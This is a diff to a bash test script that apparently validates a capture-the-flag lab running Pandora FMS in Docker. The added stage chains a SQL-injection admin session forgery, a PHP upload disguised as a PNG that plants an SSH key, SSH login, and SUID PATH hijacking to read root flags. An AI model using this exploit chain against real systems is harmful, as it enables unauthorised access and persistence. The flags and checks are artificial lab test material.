@@ -8,7 +8,7 @@ base="http://127.0.0.1:18081/pandora_console"
 cleanup() {
   if [[ -n "$tunnel_pid" ]]; then kill "$tunnel_pid" 2>/dev/null || true; wait "$tunnel_pid" 2>/dev/null || true; fi
   docker exec "$container" sh -c "sed -i '/$key_comment/d' /home/matt/.ssh/authorized_keys 2>/dev/null || true" >/dev/null 2>&1 || true
-  docker exec "$container" rm -f /tmp/ttp-pandora-events-rce /tmp/ttp-pandora-path-uid /tmp/ttp-pandora-root-flag /var/www/pandora/pandora_console/images/ttp-pandora-filemanager-check.php /home/matt/bin/tar >/dev/null 2>&1 || true
+  docker exec "$container" rm -f /tmp/ttp-pandora-events-rce /tmp/ttp-pandora-path-uid /tmp/ttp-pandora-root-flag /var/www/pandora/pandora_console/images/ttp-pandora-filemanager-check.php /var/www/pandora/pandora_console/images/ttp-pandora-filemanager-route.php /home/matt/bin/tar >/dev/null 2>&1 || true
   docker exec "$container" rmdir /home/matt/bin >/dev/null 2>&1 || true
   rm -rf "$tmp"
 }
@@ -110,4 +110,126 @@ grep -Fq 'Backup successful!' "$tmp/backup"
 grep -Fq 'FAKE_TAR_UID=0' "$tmp/backup"
 grep -Fq 'TTP{pandora_root_742_8a6c1d3e9f2b7054}' "$tmp/backup"
 test "$(docker exec "$container" stat -c '%U:%G' /root/.backup/pandora-backup.tar.gz)" = 'root:matt'
-echo 'PASS: SNMP -> Daniel SSH -> tunnel -> SQLi Matt -> Events RCE -> Matt SSH -> SUID PATH -> Root'
+
+echo '[8/8] forged admin Session -> original File Manager upload -> independent Matt SSH -> Root'
+admin_payload="' UNION SELECT 1,2,'id_usuario|s:5:\"admin\";'-- -"
+curl -fsS --max-time 20 -c "$tmp/admin-cookies" --get \
+  -H 'Host: pandora.panda.ttp' --data-urlencode "session_id=$admin_payload" \
+  "$base/include/chart_generator.php" -o "$tmp/admin-chart.html"
+admin_cookie="$(awk '$6 == "PHPSESSID" { value=$7 } END { print value }' "$tmp/admin-cookies")"
+case "$admin_cookie" in
+  ''|*[!A-Za-z0-9_-]*) echo 'SQLi administrator forgery did not return a valid PHP session cookie' >&2; exit 1 ;;
+esac
+curl -fsS --max-time 20 -b "$tmp/admin-cookies" -H 'Host: pandora.panda.ttp' \
+  "$base/index.php?sec=gsetup&sec2=godmode/setup/file_manager" -o "$tmp/admin-file-manager.html"
+grep -Fq 'Upload Files' "$tmp/admin-file-manager.html"
+python3 - "$tmp/admin-file-manager.html" "$tmp/admin-upload-fields.json" <<'PY'
+import json
+import sys
+from html.parser import HTMLParser
+
+class UploadFormParser(HTMLParser):
+    def __init__(self):
+        super().__init__()
+        self.current = None
+        self.matches = []
+
+    def handle_starttag(self, tag, attrs):
+        attrs = dict(attrs)
+        if tag == "form":
+            self.current = {"fields": {}, "has_file": False}
+        elif tag == "input" and self.current is not None:
+            name = attrs.get("name")
+            if attrs.get("type") == "file" and name == "file":
+                self.current["has_file"] = True
+            if name:
+                self.current["fields"][name] = attrs.get("value", "")
+
+    def handle_endtag(self, tag):
+        if tag == "form" and self.current is not None:
+            fields = self.current["fields"]
+            upload_flag = (
+                fields.get("upload_file_or_zip") == "1"
+                or fields.get("upload_file") == "1"
+            )
+            if self.current["has_file"] and upload_flag:
+                self.matches.append(fields)
+            self.current = None
+
+parser = UploadFormParser()
+with open(sys.argv[1], encoding="utf-8") as source:
+    parser.feed(source.read())
+if len(parser.matches) != 1:
+    raise SystemExit("expected exactly one original File Manager upload form")
+fields = parser.matches[0]
+required = ("real_directory", "directory", "hash", "hash2")
+missing = [name for name in required if not fields.get(name)]
+if missing:
+    raise SystemExit("original upload form is missing fields: " + ", ".join(missing))
+flag = "upload_file_or_zip" if fields.get("upload_file_or_zip") == "1" else "upload_file"
+fields["upload_flag_name"] = flag
+with open(sys.argv[2], "w", encoding="utf-8") as output:
+    json.dump(fields, output)
+PY
+upload_real_directory="$(python3 -c 'import json,sys; print(json.load(open(sys.argv[1]))["real_directory"])' "$tmp/admin-upload-fields.json")"
+upload_directory="$(python3 -c 'import json,sys; print(json.load(open(sys.argv[1]))["directory"])' "$tmp/admin-upload-fields.json")"
+upload_hash="$(python3 -c 'import json,sys; print(json.load(open(sys.argv[1]))["hash"])' "$tmp/admin-upload-fields.json")"
+upload_hash2="$(python3 -c 'import json,sys; print(json.load(open(sys.argv[1]))["hash2"])' "$tmp/admin-upload-fields.json")"
+upload_umask="$(python3 -c 'import json,sys; print(json.load(open(sys.argv[1])).get("umask", ""))' "$tmp/admin-upload-fields.json")"
+upload_flag_name="$(python3 -c 'import json,sys; print(json.load(open(sys.argv[1]))["upload_flag_name"])' "$tmp/admin-upload-fields.json")"
+test "$upload_real_directory" = /var/www/pandora/pandora_console/images
+test "$upload_directory" = images
+ssh-keygen -q -t ed25519 -N '' -C "$key_comment" -f "$tmp/filemanager-key"
+filemanager_pub="$(cat "$tmp/filemanager-key.pub")"
+cat > "$tmp/filemanager-route.php" <<'PHP'
+<?php
+$uid = function_exists('posix_geteuid') ? posix_geteuid() : getmyuid();
+$key = isset($_GET['key']) ? trim($_GET['key']) : '';
+if (!preg_match('/^ssh-ed25519 [A-Za-z0-9+\/=]+(?: .*)?$/', $key)) {
+    http_response_code(400);
+    echo 'INVALID_KEY';
+    exit;
+}
+$sshDir = '/home/matt/.ssh';
+if (!is_dir($sshDir) && !mkdir($sshDir, 0700, true)) {
+    http_response_code(500);
+    exit;
+}
+if (file_put_contents($sshDir.'/authorized_keys', $key."\n", LOCK_EX) === false) {
+    http_response_code(500);
+    exit;
+}
+chmod($sshDir, 0700);
+chmod($sshDir.'/authorized_keys', 0600);
+echo 'FILEMANAGER_KEY_INSTALLED:'.$uid;
+?>
+PHP
+curl -fsS --max-time 20 -b "$tmp/admin-cookies" -c "$tmp/admin-cookies" \
+  -H 'Host: pandora.panda.ttp' \
+  -F "file=@$tmp/filemanager-route.php;filename=ttp-pandora-filemanager-route.php;type=image/png" \
+  --form-string "umask=$upload_umask" \
+  --form-string "real_directory=$upload_real_directory" \
+  --form-string "directory=$upload_directory" \
+  --form-string "hash=$upload_hash" \
+  --form-string "hash2=$upload_hash2" \
+  --form-string "$upload_flag_name=1" \
+  "$base/index.php?sec=gsetup&sec2=godmode/setup/file_manager" -o "$tmp/admin-upload-response.html"
+docker exec "$container" test -s /var/www/pandora/pandora_console/images/ttp-pandora-filemanager-route.php
+test "$(docker exec "$container" stat -c '%U:%G' /var/www/pandora/pandora_console/images/ttp-pandora-filemanager-route.php)" = 'matt:matt'
+filemanager_uid="$(docker exec "$container" id -u matt)"
+filemanager_output="$(curl -fsS --max-time 20 --get -H 'Host: pandora.panda.ttp' \
+  --data-urlencode "key=$filemanager_pub" \
+  "$base/images/ttp-pandora-filemanager-route.php")"
+test "$filemanager_output" = "FILEMANAGER_KEY_INSTALLED:$filemanager_uid"
+ssh_filemanager_opts=(-o BatchMode=yes -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -i "$tmp/filemanager-key" -p 12222)
+ssh "${ssh_filemanager_opts[@]}" matt@127.0.0.1 \
+  'test "$(id -un)" = matt; grep -E "^(NoNewPrivs|Seccomp):" /proc/self/status; cat /home/matt/user.txt' > "$tmp/filemanager-ssh"
+awk '$1=="NoNewPrivs:" && $2=="0" {found=1} END {exit !found}' "$tmp/filemanager-ssh"
+grep -Fq 'TTP{pandora_matt_742_3f9d0a6c7b2e1d85}' "$tmp/filemanager-ssh"
+ssh "${ssh_filemanager_opts[@]}" matt@127.0.0.1 \
+  "PATH=/home/matt/bin:/usr/bin:/bin /usr/bin/pandora_backup" > "$tmp/filemanager-backup"
+grep -Fq 'Backup successful!' "$tmp/filemanager-backup"
+grep -Fq 'FAKE_TAR_UID=0' "$tmp/filemanager-backup"
+grep -Fq 'TTP{pandora_root_742_8a6c1d3e9f2b7054}' "$tmp/filemanager-backup"
+test "$(docker exec "$container" stat -c '%U:%G' /root/.backup/pandora-backup.tar.gz)" = 'root:matt'
+echo 'PASS: Events route -> Matt SSH -> Root; File Manager route -> Matt SSH -> Root'
